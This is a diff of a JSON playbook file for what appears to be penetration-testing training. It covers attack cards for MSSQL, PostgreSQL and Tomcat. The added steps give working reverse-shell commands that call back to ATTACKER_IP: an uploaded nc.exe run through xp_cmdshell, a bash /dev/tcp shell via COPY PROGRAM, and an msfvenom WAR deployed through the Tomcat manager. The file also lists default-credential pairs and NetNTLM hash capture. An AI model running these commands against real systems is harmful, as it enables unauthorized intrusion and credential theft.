@@ -5829,7 +5829,7 @@
   "kind": "check",
   "env": "kali",
   "title": "MSSQL exploitation - xp_cmdshell, impersonation and hash capture (1433)",
-  "objective": "Turn an MSSQL login into command execution on the host, a captured NetNTLM hash, or a higher-privileged database role.",
+  "objective": "Turn an MSSQL login into command execution, a shell on the Windows host, a captured NetNTLM hash, or a higher-privileged database role.",
   "description": "Log in, check the effective SQL role, then choose the pill that matches the result. A sysadmin can test xp_cmdshell. A lower-privileged login should check impersonation and linked servers, then data and hash capture if permitted.",
   "ports": [
    "1433"
@@ -5862,7 +5862,7 @@
     "route": "1 · Sysadmin"
    }
   ],
-  "expected": "A successful mssqlclient login gives an SQL> prompt. IS_SRVROLEMEMBER returns 1 for sysadmin, 0 for a non-member, or NULL if SQL cannot determine membership. After impersonation or a linked-server hop, run the role check again. A captured SMB authentication attempt is a lead, not proof that the password is known.",
+  "expected": "A successful mssqlclient login gives an SQL> prompt. IS_SRVROLEMEMBER returns 1 for sysadmin, 0 for a non-member, or NULL if SQL cannot determine membership. After impersonation or a linked-server hop, run the role check again. A captured SMB authentication attempt is a lead, not proof that the password is known. A successful callback gives a cmd.exe prompt in the Kali listener as the SQL Server service account.",
   "interpretation": "Start with the observed SQL role, not the account name. If sysadmin is 1, enable xp_cmdshell only when needed, verify the Windows identity and privileges, then follow the Windows privilege escalation card if the service account is not already SYSTEM. If sysadmin is 0, inspect impersonation grants that apply to your login; only switch to a principal you can impersonate, then recheck the role. Review linked servers and the effective login on each one. Read accessible application data for credentials. A UNC path through xp_dirtree may elicit an SMB authentication attempt if the procedure is allowed and the SQL host can reach your listener; a captured NetNTLM response still needs a separate route to become useful. If the role check is NULL, verify access and do not assume either route. Record each result in Evidence and add any credential to Loot.",
   "decision": [
    {
@@ -5909,6 +5909,11 @@
     "id": "v3-ad-3",
     "title": "Kerberoasting",
     "why": "where a cracked MSSQLSvc service account comes from"
+   },
+   {
+    "id": "v3-sa-39",
+    "title": "Token & privilege abuse (Potatoes)",
+    "why": "after a service-account shell with SeImpersonatePrivilege, verify the privilege escalation conditions"
    }
   ],
   "alternatives": [
@@ -5921,18 +5926,40 @@
     "useWhen": "the helper is unavailable"
    },
    {
-    "cmd": "xp_cmdshell whoami /priv",
-    "explanation": "Confirm the Windows identity and privileges of the spawned process. Use the Windows privilege escalation card if needed; SeImpersonate alone is a lead, not proof of SYSTEM.",
+    "cmd": "xp_cmdshell whoami && whoami /priv",
+    "explanation": "At SQL>: record the Windows service identity and privileges. SeImpersonatePrivilege is a lead for the Windows privilege escalation card; this is not yet SYSTEM.",
     "section": "VERIFY HOST ACCESS",
     "route": "1 · Sysadmin"
    },
    {
-    "cmd": "EXEC xp_cmdshell 'whoami /priv';",
+    "cmd": "EXEC xp_cmdshell 'whoami && whoami /priv';",
     "explanation": "Fallback SQL form if the mssqlclient xp_cmdshell helper is unavailable.",
     "section": "VERIFY HOST ACCESS",
     "route": "1 · Sysadmin",
     "fallback": true,
     "useWhen": "the helper is unavailable"
+   },
+   {
+    "cmd": "rlwrap nc -lvnp 4444",
+    "explanation": "Kali, in a second terminal: listen before starting the callback. Use the current Attacker IP in the SQL command; the target must be able to reach it through your pivot.",
+    "section": "OPTIONAL · INTERACTIVE SHELL",
+    "route": "1 · Sysadmin",
+    "workflow": true
+   },
+   {
+    "cmd": "upload /usr/share/windows-binaries/nc.exe C:\\Users\\Public\\nc.exe",
+    "explanation": "At SQL>: mssqlclient reads nc.exe from Kali and uploads it to MS02. This helper is part of the SQL client; do not run it inside cmd.exe.",
+    "section": "OPTIONAL · INTERACTIVE SHELL",
+    "route": "1 · Sysadmin",
+    "workflow": true,
+    "client": "mssqlclient"
+   },
+   {
+    "cmd": "xp_cmdshell C:\\Users\\Public\\nc.exe ATTACKER_IP 4444 -e cmd.exe",
+    "explanation": "At SQL>: connect back to the listener for an interactive Windows command shell. The SQL prompt may wait while the shell is open. The callback is the SQL Server service account, not SYSTEM. If it does not arrive, check the MS02-to-Kali return route.",
+    "section": "OPTIONAL · INTERACTIVE SHELL",
+    "route": "1 · Sysadmin",
+    "workflow": true
    },
    {
     "cmd": "enum_impersonate",
@@ -6040,7 +6067,7 @@
   "pickerAll": "All routes",
   "pickerDefault": "Check role",
   "pickerLocalOnly": true,
-  "pickerNote": "IS_SRVROLEMEMBER: 1 = Sysadmin; 0 = Low privilege; NULL = verify the login and permissions. Select the observed result.",
+  "pickerNote": "IS_SRVROLEMEMBER: 1 = Sysadmin; 0 = Low privilege; NULL = verify the login and permissions. The Sysadmin route shows the handoff from one-shot xp_cmdshell to a callback shell.",
   "routeOrder": [
    "Check role",
    "1 · Sysadmin",
@@ -6746,8 +6773,8 @@
   ],
   "commands": [
    {
-    "cmd": "psql -h $IP -U '<USER>' -d postgres -c 'SELECT usename,usesuper FROM pg_user;'",
-    "explanation": "Find out who is superuser before planning anything. usesuper true is the whole requirement. postgres:postgres is the default pair to try first",
+    "cmd": "psql -h $IP -U '<USER>' -d postgres -c \"SELECT current_user AS login, r.rolsuper, pg_has_role(current_user, 'pg_execute_server_program', 'member') AS can_run_program FROM pg_roles r WHERE r.rolname=current_user;\"",
+    "explanation": "Check whether this login is superuser or belongs to pg_execute_server_program. Either can run COPY PROGRAM; a valid login alone cannot.",
     "section": "CLASSIFY",
     "route": [
      "Check role",
@@ -6756,8 +6783,8 @@
     ]
    },
    {
-    "cmd": "psql -h $IP -U '<USER>' -d postgres -c \"CREATE TABLE c(o text); COPY c FROM PROGRAM 'id'; SELECT * FROM c;\"",
-    "explanation": "Command execution. Replace id with your reverse shell one-liner once it works",
+    "cmd": "psql -h $IP -U '<USER>' -d postgres -c \"CREATE TEMP TABLE atlas_cmd(line text); COPY atlas_cmd FROM PROGRAM 'id'; SELECT * FROM atlas_cmd;\"",
+    "explanation": "Prove remote command execution as the PostgreSQL OS service account. A TEMP table avoids leaving a persistent table or failing on a second run.",
     "section": "EXECUTE",
     "route": [
      "Program execution"
@@ -6769,7 +6796,9 @@
     "section": "SERVER FILE",
     "route": [
      "Program execution"
-    ]
+    ],
+    "fallback": true,
+    "useWhen": "COPY PROGRAM is denied but server-file read is permitted"
    },
    {
     "cmd": "psql -h $IP -U '<USER>' -l",
@@ -6780,7 +6809,7 @@
     ]
    }
   ],
-  "expected": "The pg_user query prints a usename and usesuper column. The COPY runs and SELECT prints the command output as rows; without privilege it errors with must be superuser or a member of the pg_execute_server_program role. pg_read_file returns the file contents or a permission error.",
+  "expected": "The role check shows rolsuper or can_run_program. The COPY proof prints id as a row; without permission it reports superuser or pg_execute_server_program is required. A successful callback gives a shell as the PostgreSQL OS service account.",
   "interpretation": "Confirm superuser first, because without it the interesting half of this card is unavailable and you should spend the time reading databases instead. With it, COPY FROM PROGRAM is reliable, needs nothing installed on the target, and runs as the postgres system user - which is usually enough to read application files and often enough to find a route onward. Put your reverse shell one-liner in the PROGRAM string rather than trying to hold an interactive session through SQL; the table-and-select pattern is only there to show you output while you are testing. Default credentials carry this service more often than any exploit: postgres with the password postgres and postgres with no password at all are both common on lab builds, so try them before you go looking for a credential elsewhere. A non-superuser login still earns its time - read every database for application passwords, which are reused for SSH and the web app far more often than they should be.",
   "decision": [
    {
@@ -6826,9 +6855,16 @@
   ],
   "alternatives": [
    {
+    "cmd": "rlwrap nc -lvnp 4444",
+    "explanation": "Kali, second terminal: start this listener before the COPY PROGRAM callback. Use the current Attacker IP in the next line.",
+    "section": "INTERACTIVE SHELL",
+    "route": "Program execution",
+    "workflow": true
+   },
+   {
     "cmd": "psql -h $IP -U '<USER>' -d postgres -c \"COPY (SELECT '') TO PROGRAM 'bash -c \\\"bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1\\\"';\"",
-    "explanation": "Straight to a reverse shell, no table needed. Start your listener first",
-    "section": "EXECUTE",
+    "explanation": "Kali: run after the listener starts. COPY PROGRAM executes on the PostgreSQL host and calls back as its OS service account; a Kali-to-host pivot does not guarantee the reverse route.",
+    "section": "INTERACTIVE SHELL",
     "route": [
      "Program execution"
     ],
@@ -6858,7 +6894,7 @@
   "pickerLocalOnly": true,
   "pickerLabel": "Database result",
   "pickerDefault": "Check role",
-  "pickerNote": "Choose the observed privileges. COPY PROGRAM needs an authorized server role; a login alone is insufficient.",
+  "pickerNote": "Check the current role: superuser or membership in pg_execute_server_program can run COPY PROGRAM. Choose Program execution only after proving that permission.",
   "routeOrder": [
    "Check role",
    "Program execution",
@@ -7344,22 +7380,33 @@
   "commands": [
    {
     "cmd": "curl -s -u '<USER>':'<PASS>' http://$IP:8080/manager/text/list",
-    "explanation": "Confirm the credential and see what is deployed. tomcat/tomcat, tomcat/s3cret and admin/admin are the usual pairs"
+    "explanation": "Confirm the credential and see what is deployed. tomcat/tomcat, tomcat/s3cret and admin/admin are the usual pairs",
+    "section": "CHECK MANAGER",
+    "route": [
+     "Check manager",
+     "Manager access"
+    ]
    },
    {
-    "cmd": "msfvenom -p java/jsp_shell_reverse_tcp LHOST=ATTACKER_IP LPORT='<PORT>' -f war -o rev.war",
-    "explanation": "Build the WAR. The jsp payload runs inside Tomcat itself and needs nothing installed on the target"
+    "cmd": "msfvenom -p java/jsp_shell_reverse_tcp LHOST=ATTACKER_IP LPORT=4444 -f war -o rev.war",
+    "explanation": "Build the WAR. The jsp payload runs inside Tomcat itself and needs nothing installed on the target",
+    "section": "BUILD PAYLOAD",
+    "route": "Manager access"
    },
    {
     "cmd": "curl -s -u '<USER>':'<PASS>' --upload-file rev.war \"http://$IP:8080/manager/text/deploy?path=/rev\"",
-    "explanation": "Deploy it. Start your listener before the next step, not after"
+    "explanation": "Deploy it. Start your listener before the next step, not after",
+    "section": "DEPLOY",
+    "route": "Manager access"
    },
    {
-    "cmd": "curl -s http://$IP:8080/rev/",
-    "explanation": "Trigger it. The request hangs while your listener catches the shell"
+    "cmd": "rlwrap nc -lvnp 4444",
+    "explanation": "Kali, second terminal: listen on the same port as the WAR payload before triggering it. The Tomcat host must reach ATTACKER_IP.",
+    "section": "LISTEN",
+    "route": "Manager access"
    }
   ],
-  "expected": "The list call prints OK followed by a line per application, or a 403 with an access denied page. msfvenom prints the payload size and writes rev.war. The deploy prints OK - Deployed application. The trigger request hangs and your listener prints a connection.",
+  "expected": "The list call prints OK followed by a line per application, or a 403 with an access denied page. msfvenom prints the payload size and writes rev.war. The deploy prints OK - Deployed application. The trigger request hangs and your listener prints a connection. A successful trigger produces a callback as the Tomcat service account.",
   "interpretation": "Check which manager you can reach before you plan: /manager/html is the interface, /manager/text is the scriptable one the commands above use, and /host-manager is a different application with different credentials. A 403 rather than a 401 usually means the manager is restricted by address, which is worth noting as something a pivot might solve later. Default credentials carry this far more often than any exploit. Work through the standard pairs by hand before reaching for a brute force, and check tomcat-users.xml if any file read is available to you anywhere else on the box - it holds the passwords in cleartext. Undeploy your WAR when you are done. It is good practice, it keeps the box usable for the next thing you try, and on the exam it keeps your own report accurate. If the manager is unreachable, this card is finished but Tomcat is not - check the version for the path traversal and deserialisation CVEs, and check AJP on 8009 separately.",
   "decision": [
    {
@@ -7401,13 +7448,39 @@
   "priority": 30,
   "alternatives": [
    {
+    "cmd": "curl -s http://$IP:8080/rev/",
+    "explanation": "Kali: request the deployed WAR after the listener starts. A callback gives a shell as the Tomcat service account; the curl request may wait while the shell is open.",
+    "section": "TRIGGER CALLBACK",
+    "route": "Manager access",
+    "workflow": true
+   },
+   {
     "cmd": "curl -s -u '<USER>':'<PASS>' 'http://$IP:8080/manager/text/undeploy?path=/rev'",
-    "explanation": "Clean up after yourself; it also frees the path if a deploy half-failed"
+    "explanation": "Clean up after yourself; it also frees the path if a deploy half-failed",
+    "section": "CLEAN UP",
+    "route": "Manager access",
+    "workflow": true
    },
    {
     "cmd": "curl -s -o /dev/null -w '%{http_code}\\n' http://$IP:8080/manager/html",
-    "explanation": "401 means the manager is there and wants a credential; 403 means it is restricted by address, which a pivot may solve"
+    "explanation": "401 means the manager is there and wants a credential; 403 means it is restricted by address, which a pivot may solve",
+    "section": "CHECK MANAGER",
+    "route": [
+     "Check manager",
+     "No manager"
+    ],
+    "workflow": true
    }
+  ],
+  "workflow": true,
+  "pickerLocalOnly": true,
+  "pickerLabel": "Manager result",
+  "pickerDefault": "Check manager",
+  "pickerNote": "Confirm manager access first. Choose Manager access only when the credential can list or deploy applications; a 401 or 403 leaves the deploy route closed.",
+  "routeOrder": [
+   "Check manager",
+   "Manager access",
+   "No manager"
   ]
  },
  {
